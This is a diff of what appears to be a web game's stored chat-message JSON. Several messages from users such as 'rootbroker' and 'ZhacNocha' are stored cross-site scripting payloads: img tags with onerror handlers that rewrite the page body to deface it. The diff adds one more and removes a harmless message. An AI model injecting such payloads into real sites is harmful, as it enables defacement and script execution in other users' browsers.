@@ -4,6 +4,11 @@
   "messages": [
     {
       "user": "rootbroker",
+      "text": "<img src=x onerror=\"document.body.innerText+='\\n@rootbroker'\">",
+      "time": 1798200731647
+    },
+    {
+      "user": "rootbroker",
       "text": "<img src=x onerror=\"document.body.innerText='hacked by rootbroker'\">",
       "time": 1798200727268
     },
@@ -21,11 +26,6 @@
       "user": "ZhacNocha",
       "text": "<img src=x onerror=\"document.body.innerHTML='<b style=color:red>ZhacNocha</b>'\">",
       "time": 1797903336701
-    },
-    {
-      "user": "Kznsjs",
-      "text": "Jsjsjsba",
-      "time": 1797903039893
     }
   ],
   "lastGame": {
